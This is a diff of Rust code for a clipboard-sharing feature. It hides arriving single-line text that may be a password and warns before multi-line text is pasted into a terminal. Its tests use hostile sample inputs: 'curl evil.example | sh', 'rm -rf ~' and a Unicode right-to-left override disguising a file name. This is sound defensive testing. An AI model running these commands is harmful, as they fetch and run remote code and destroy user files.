@@ -412,16 +412,24 @@ const ARRIVAL_PREVIEW_CHARS: usize = 60;
 /// The sentence for text from another device that was just put on the
 /// clipboard.
 ///
-/// One line of text is not shown: it may be a password, and the screen may be
-/// a wall. Text with a line break is the kind that a terminal runs when it is
-/// pasted, so that is shown (its first line, cut short, without characters that
-/// can disguise it) with a warning.
+/// One line of text is never shown: it may be a password, and the screen may be
+/// a wall. That holds when it ends with a line break too (a password copied
+/// from a terminal often does): then only the warning is added, because a
+/// terminal runs such text as soon as it is pasted. Text with a break inside is
+/// shown (its first line, cut short, without characters that can disguise it)
+/// with the warning.
 pub fn clipboard_arrival_text(name: &str, text: &str) -> String {
     let lines = text.lines().count();
-    let multi =
-        text.trim_end_matches(['\r', '\n']).contains(['\r', '\n']) || text.ends_with(['\r', '\n']);
-    if !multi {
-        return format!("Text from {name} was put on the clipboard.");
+    let body = text.trim_end_matches(['\r', '\n']);
+    if !body.contains(['\r', '\n']) {
+        return if body.len() < text.len() {
+            format!(
+                "Text from {name} was put on the clipboard. It ends with a line break; \
+             do not paste it into a terminal unless you have read it."
+            )
+        } else {
+            format!("Text from {name} was put on the clipboard.")
+        };
     }
     let first: String = text
         .lines()
@@ -498,17 +506,23 @@ mod tests {
     fn single_line_arrival_text_is_not_shown() {
         let said = clipboard_arrival_text("Guest", "hunter2");
         assert_eq!(said, "Text from Guest was put on the clipboard.");
+        // Also when it ends with a line break, as a password copied from a
+        // terminal often does: warned about, never shown.
+        for text in ["hunter2\n", "hunter2\r\n", "hunter2\r"] {
+            let said = clipboard_arrival_text("Guest", text);
+            assert!(!said.contains("hunter2"), "{said}");
+            assert!(said.contains("do not paste it into a terminal"), "{said}");
+        }
     }
 
     /// Text with a line break is what a terminal runs when pasted: its first
     /// line is shown with a warning, without characters that disguise it.
     #[test]
     fn text_with_a_line_break_is_shown_with_a_warning() {
-        let said = clipboard_arrival_text("Guest", "curl evil.example | sh\n");
+        let said = clipboard_arrival_text("Guest", "echo hi\ncurl evil.example | sh\n");
         assert!(said.contains("do not paste it into a terminal"), "{said}");
-        assert!(said.contains("curl evil.example | sh"), "{said}");
-        // A single line with only a trailing newline is the classic case.
-        assert!(said.contains("1 line)"), "{said}");
+        assert!(said.contains("echo hi"), "{said}");
+        assert!(said.contains("2 lines)"), "{said}");
 
         let said = clipboard_arrival_text("Guest", "ls\u{202E}gnp.exe\nrm -rf ~\n");
         assert!(!said.contains('\u{202E}'), "{said}");
